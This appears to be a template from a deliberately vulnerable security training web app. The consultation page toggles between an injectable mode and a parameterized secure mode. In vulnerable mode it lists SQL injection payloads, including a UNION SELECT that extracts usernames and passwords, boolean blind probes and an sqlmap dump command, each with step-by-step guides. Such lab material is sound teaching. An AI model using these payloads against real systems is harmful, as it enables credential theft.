@@ -1,0 +1,276 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Consultation — NexPhone Security Lab</title>
+  <script src="{{ url_for('static', filename='theme.js') }}"></script>
+  <link rel="stylesheet" href="{{ url_for('static', filename='style.css') }}">
+</head>
+<body>
+
+<nav class="nav">
+  <div style="display:flex; align-items:center; gap: 1rem;">
+    <a href="{{ url_for('index') }}" class="nav-brand"><span>⬡</span> {{ _('nav_brand') }}</a>
+    <div class="lang-toggle" style="font-size: 0.8rem;">
+      {% if lang == 'en' %}
+      <a href="{{ url_for('set_lang', lang_code='en') }}" style="text-decoration: none; color: var(--accent); font-weight: bold;">EN</a>
+      {% else %}
+      <a href="{{ url_for('set_lang', lang_code='en') }}" style="text-decoration: none; color: var(--text-muted); font-weight: normal;">EN</a>
+      {% endif %}
+      | 
+      {% if lang == 'vi' %}
+      <a href="{{ url_for('set_lang', lang_code='vi') }}" style="text-decoration: none; color: var(--accent); font-weight: bold;">VI</a>
+      {% else %}
+      <a href="{{ url_for('set_lang', lang_code='vi') }}" style="text-decoration: none; color: var(--text-muted); font-weight: normal;">VI</a>
+      {% endif %}
+    </div>
+    <!-- Theme Toggle -->
+    <button class="theme-toggle" id="themeToggle" onclick="toggleTheme()" title="Toggle Light/Dark Mode"></button>
+  </div>
+  <ul class="nav-links">
+    <li><a href="{{ url_for('index') }}">{{ _('nav_shop') }}</a></li>
+    <li><a href="{{ url_for('search') }}">{{ _('nav_search') }}</a></li>
+    <li><a href="{{ url_for('consult') }}" class="active">{{ _('nav_consult') }}</a></li>
+    {% if session.get('role') == 'admin' %}<li><a href="{{ url_for('admin') }}">{{ _('nav_admin') }}</a></li>{% endif %}
+    {% if session.get('user_id') %}
+    <li><a href="{{ url_for('logout') }}" class="btn btn-outline btn-sm">{{ _('nav_logout') }}</a></li>
+    {% else %}
+    <li><a href="{{ url_for('login') }}" class="btn btn-primary btn-sm">{{ _('nav_login') }}</a></li>
+    {% endif %}
+  </ul>
+  {% if secure_mode %}
+  <span class="mode-badge secure">{{ _('mode_secure') }}</span>
+  {% else %}
+  <span class="mode-badge vuln">{{ _('mode_vuln') }}</span>
+  {% endif %}
+</nav>
+
+<div class="container page-wrapper" style="display:flex;gap:2.5rem;flex-wrap:wrap;align-items:flex-start;">
+
+  <!-- Form -->
+  <div style="flex:1;min-width:280px;max-width:480px;">
+    <div class="hero" style="padding-bottom:1.5rem;">
+      <p class="hero-label">{{ _('consult_label') }}</p>
+      <h1 class="page-title">{{ _('consult_title') }}</h1>
+      <p class="page-subtitle">
+        {% if not secure_mode %}
+        <span style="color:var(--danger);">{{ _('consult_vuln_desc') }}</span>
+        {% else %}
+        <span style="color:var(--success);">{{ _('consult_sec_desc') }}</span>
+        {% endif %}
+      </p>
+    </div>
+
+    {% if success %}
+    <div class="alert alert-success">
+      {{ _('consult_success') }}
+    </div>
+    {% endif %}
+
+    {% if error %}
+    <div class="alert alert-danger">⚠ {{ error }}</div>
+    {% endif %}
+
+    <div class="form-card" style="max-width:100%;">
+      <form method="POST" action="{{ url_for('consult') }}" autocomplete="off">
+        <div class="form-group">
+          <label class="form-label">{{ _('consult_name') }}</label>
+          <input type="text" name="name" class="form-control"
+                 placeholder="{{ _('consult_name_pl') }}" required>
+        </div>
+        <div class="form-group">
+          <label class="form-label">{{ _('consult_phone') }}</label>
+          <input type="text" name="phone" class="form-control"
+                 placeholder="{{ _('consult_phone_pl') }}" required>
+        </div>
+        <div class="form-group">
+          <label class="form-label">{{ _('consult_msg') }}</label>
+          <textarea name="message" class="form-control"
+                    rows="4" placeholder="{{ _('consult_msg_pl') }}" required></textarea>
+        </div>
+        <button type="submit" class="btn btn-primary" style="width:100%;justify-content:center;">
+          {{ _('btn_submit') }}
+        </button>
+      </form>
+    </div>
+
+    <!-- Raw SQL (vulnerable mode after submit) -->
+    {% if raw_sql %}
+    <div style="margin-top:1.5rem;">
+      <p style="font-family:var(--mono);font-size:.7rem;color:var(--danger);text-transform:uppercase;letter-spacing:1px;margin-bottom:.5rem;">
+        {{ _('sql_executed') }}
+      </p>
+      <div class="sql-box">{{ raw_sql }}</div>
+    </div>
+    {% endif %}
+  </div>
+
+  <!-- Attack Lab -->
+  {% if not secure_mode %}
+  <div style="flex:1;min-width:280px;max-width:460px;">
+    <div class="lab-panel" style="margin-top:0;">
+      <div class="lab-panel-title">{{ _('lab_ins_title') }}</div>
+
+      <p style="color:var(--text-muted);font-size:.82rem;line-height:1.6;margin-bottom:1rem;">
+        {{ _('lab_ins_desc') }}
+      </p>
+
+      <!-- INSERT query template -->
+      <p style="font-family:var(--mono);font-size:.7rem;color:var(--text-muted);margin-bottom:.4rem;">INSERT query (name field):</p>
+      <div class="sql-box">INSERT INTO consultations (name, phone, message)
+VALUES ('{name}', '{phone}', '{message}')</div>
+
+      <!-- Read-back query template -->
+      <p style="font-family:var(--mono);font-size:.7rem;color:var(--text-muted);margin-bottom:.4rem;margin-top:.75rem;">SELECT read-back query (name field):</p>
+      <div class="sql-box">SELECT * FROM consultations WHERE name = '{name}'</div>
+
+      <p style="font-family:var(--mono);font-size:.7rem;color:var(--warning);text-transform:uppercase;letter-spacing:1px;margin:1rem 0 .5rem;">
+        Attack payloads — click for guide:
+      </p>
+      <ul class="payload-list">
+        <li class="payload-item" onclick="showConsultGuide(0)">
+          ' UNION SELECT 1, username, password, role FROM users --
+        </li>
+        <li class="payload-item" onclick="showConsultGuide(1)">
+          ' ORDER BY 100 --
+        </li>
+        <li class="payload-item" onclick="showConsultGuide(2)">
+          test' AND '1'='1
+        </li>
+        <li class="payload-item" onclick="showConsultGuide(3)">
+          test' AND '1'='2
+        </li>
+      </ul>
+
+      <div style="margin-top:1.25rem;padding:.75rem;background:rgba(255,77,106,.06);border:1px solid rgba(255,77,106,.2);border-radius:8px;">
+        <p style="font-size:.78rem;color:#ff9a9a;line-height:1.6;">
+          <strong>{{ _('lab_ins_try') }}</strong> {{ _('lab_ins_try2') }}
+        </p>
+      </div>
+
+      <div style="margin-top:.75rem;padding:.75rem;background:rgba(79,158,255,.06);border:1px solid rgba(79,158,255,.2);border-radius:8px;">
+        <p style="font-size:.78rem;color:var(--accent);line-height:1.6;">
+          <strong>SQLMap:</strong><br>
+          <code class="code-inline" style="word-break:break-all;display:block;margin-top:.3rem;">
+            sqlmap -u "http://127.0.0.1:5000/consult" --data="name=test&phone=123&message=hi" --method=POST --dump
+          </code>
+        </p>
+      </div>
+    </div>
+
+    <!-- Payload Guide Modal -->
+    <div class="payload-modal-overlay" id="payloadModal" onclick="if(event.target===this)closePayloadGuide()">
+      <div class="payload-modal">
+        <div class="payload-modal-header">
+          <span id="modalTitle">Payload Guide</span>
+          <button onclick="closePayloadGuide()" style="background:none;border:none;color:var(--text-muted);font-size:1.2rem;cursor:pointer;">✕</button>
+        </div>
+        <div class="payload-modal-body" id="modalBody"></div>
+      </div>
+    </div>
+
+    <script>
+    const consultGuides = [
+      {
+        title: "UNION — Extract Users via Read-back",
+        steps: [
+          { label: "Name field", value: "' UNION SELECT 1, username, password, role FROM users --", desc: "Paste this into the Name field" },
+          { label: "Phone", value: "(any value)", desc: "Enter any phone number" },
+          { label: "Message", value: "(any value)", desc: "Enter any message" },
+          { label: "Click", value: "Submit Request →", desc: "Submit the form" }
+        ],
+        sql: "INSERT → will ERROR (broken syntax)\nSELECT * FROM consultations WHERE name = '' UNION SELECT 1, username, password, role FROM users --'",
+        explain: "The INSERT statement will fail because the injected UNION breaks its syntax. However, the app then executes a SELECT read-back query on the name field — this is where the UNION injection succeeds. The consultations table has 4 columns (id, name, phone, message), matching the 4 columns from users."
+      },
+      {
+        title: "ORDER BY — Column Count Discovery",
+        steps: [
+          { label: "Name field", value: "' ORDER BY 100 --", desc: "Paste this into the Name field" },
+          { label: "Phone", value: "(any value)", desc: "Enter any phone number" },
+          { label: "Message", value: "(any value)", desc: "Enter any message" },
+          { label: "Click", value: "Submit Request →", desc: "Submit the form" }
+        ],
+        sql: "SELECT * FROM consultations WHERE name = '' ORDER BY 100 --'",
+        explain: "ORDER BY 100 causes an error because the consultations table only has 4 columns. Use ORDER BY 4 (success) and ORDER BY 5 (error) to discover the exact column count before crafting UNION payloads."
+      },
+      {
+        title: "Boolean Blind — TRUE (read-back)",
+        steps: [
+          { label: "Name field", value: "test' AND '1'='1", desc: "Paste this into the Name field" },
+          { label: "Phone", value: "(any value)", desc: "Enter any phone number" },
+          { label: "Message", value: "(any value)", desc: "Enter any message" },
+          { label: "Click", value: "Submit Request →", desc: "Submit the form" }
+        ],
+        sql: "SELECT * FROM consultations WHERE name = 'test' AND '1'='1'",
+        explain: "The closing quote from the SQL template completes '1'='1'. This is always TRUE, so if a row with name='test' exists, it will be returned. Note: no -- comment needed here because the quote balances naturally."
+      },
+      {
+        title: "Boolean Blind — FALSE (read-back)",
+        steps: [
+          { label: "Name field", value: "test' AND '1'='2", desc: "Paste this into the Name field" },
+          { label: "Phone", value: "(any value)", desc: "Enter any phone number" },
+          { label: "Message", value: "(any value)", desc: "Enter any message" },
+          { label: "Click", value: "Submit Request →", desc: "Submit the form" }
+        ],
+        sql: "SELECT * FROM consultations WHERE name = 'test' AND '1'='2'",
+        explain: "'1'='2' is always FALSE, so no results are returned. Comparing TRUE vs FALSE responses confirms the injection point works on the read-back query."
+      }
+    ];
+
+    function showConsultGuide(index) {
+      const guide = consultGuides[index];
+      const modal = document.getElementById('payloadModal');
+      document.getElementById('modalTitle').textContent = guide.title;
+
+      let html = '<div class="payload-steps">';
+      guide.steps.forEach((step, i) => {
+        html += `<div class="payload-step">
+          <div class="payload-step-num">${i + 1}</div>
+          <div class="payload-step-content">
+            <div class="payload-step-label">${step.label}</div>
+            <div class="payload-step-value">${step.value}</div>
+            <div class="payload-step-desc">${step.desc}</div>
+          </div>
+        </div>`;
+      });
+      html += '</div>';
+      html += `<div class="payload-sql-preview">
+        <div class="payload-sql-label">Resulting SQL:</div>
+        <div class="sql-box" style="margin:0.5rem 0;white-space:pre-wrap;">${guide.sql}</div>
+      </div>`;
+      html += `<div class="payload-explain">${guide.explain}</div>`;
+
+      document.getElementById('modalBody').innerHTML = html;
+      modal.classList.add('active');
+    }
+
+    function closePayloadGuide() {
+      document.getElementById('payloadModal').classList.remove('active');
+    }
+
+    document.addEventListener('keydown', e => { if (e.key === 'Escape') closePayloadGuide(); });
+    </script>
+  </div>
+
+  {% else %}
+  <div style="flex:1;min-width:280px;max-width:440px;">
+    <div class="lab-panel" style="margin-top:0;border-color:rgba(46,213,115,.3);">
+      <div class="lab-panel-title" style="color:var(--success);">{{ _('lab_sec_auth_title') }}</div>
+      <p style="color:var(--text-muted);font-size:.85rem;line-height:1.6;margin-bottom:1rem;">
+        {{ _('lab_sec_auth_desc1') }}<strong style="color:var(--success);">{{ _('lab_sec_auth_desc2') }}</strong>.
+      </p>
+      <div class="sql-box secure">INSERT INTO consultations (name, phone, message)
+VALUES (?, ?, ?)</div>
+      <p style="color:var(--text-muted);font-size:.82rem;margin-top:1rem;">
+        {{ _('lab_sec_auth_end') }}
+      </p>
+    </div>
+  </div>
+  {% endif %}
+
+</div>
+
+<footer class="footer">{{ _('footer_text') }}</footer>
+</body>
+</html>
